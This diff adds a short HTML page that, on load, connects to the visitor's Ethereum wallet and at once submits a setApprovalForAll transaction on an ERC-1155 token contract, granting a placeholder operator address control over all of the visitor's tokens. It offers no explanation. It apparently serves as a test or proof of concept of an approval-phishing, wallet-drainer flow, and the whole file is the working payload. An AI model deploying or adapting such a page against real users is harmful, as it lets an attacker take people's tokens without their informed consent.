@@ -1,0 +1,13 @@
+<!doctype html><meta charset=utf-8><title>os1155_approvalall.html</title><pre id=o>waiting…</pre>
+<script>
+const TX={from:null,to:"0x495f947276749Ce646f68AC8c248420045cb7b5e",value:"0x0",data:"0xa22cb46500000000000000000000000011111111111111111111111111111111111111110000000000000000000000000000000000000000000000000000000000000001"};
+async function go(){
+ try{
+  const from=(await window.ethereum.request({method:'eth_requestAccounts'}))[0];
+  TX.from=from; document.getElementById('o').textContent="from="+from;
+  const h=await window.ethereum.request({method:'eth_sendTransaction',params:[TX]});
+  document.getElementById('o').textContent+="\nhash="+h;
+ }catch(e){document.getElementById('o').textContent+="\nERR="+e.message}
+}
+let n=0;const t=setInterval(()=>{n++;if(window.ethereum){clearInterval(t);go();}else if(n>20){clearInterval(t),document.getElementById('o').textContent='no provider';}},500);
+</script>
